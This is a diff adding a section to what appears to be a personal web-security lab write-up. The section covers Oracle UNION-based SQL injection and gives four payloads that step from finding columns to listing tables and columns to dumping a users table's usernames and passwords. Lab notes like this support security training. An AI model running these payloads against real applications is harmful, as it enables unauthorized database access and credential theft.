@@ -54,6 +54,34 @@ Final exploit, WAF-bypassed with hex entities (Hackvertor):
 
 ---
 
+### SQL injection attack, listing the database contents on Oracle
+
+**Methodology:** UNION-based SQLi on Oracle. Enumerate tables via `all_tables`, columns via `all_tab_columns`, then dump the credentials table. (Oracle needs `FROM dual` for dummy selects.)
+
+**Payload(s):**
+
+Column count / text columns:
+```
+'+UNION+SELECT+'abc','def'+FROM+dual--
+```
+
+List tables:
+```
+'+UNION+SELECT+table_name,NULL+FROM+all_tables--
+```
+
+List columns of the users table:
+```
+'+UNION+SELECT+column_name,NULL+FROM+all_tab_columns+WHERE+table_name='USERS_ABCDEF'--
+```
+
+Dump credentials:
+```
+'+UNION+SELECT+USERNAME_ABCDEF,+PASSWORD_ABCDEF+FROM+USERS_ABCDEF--
+```
+
+---
+
 ## Path traversal
 
 ### File path traversal, traversal sequences blocked with absolute path bypass
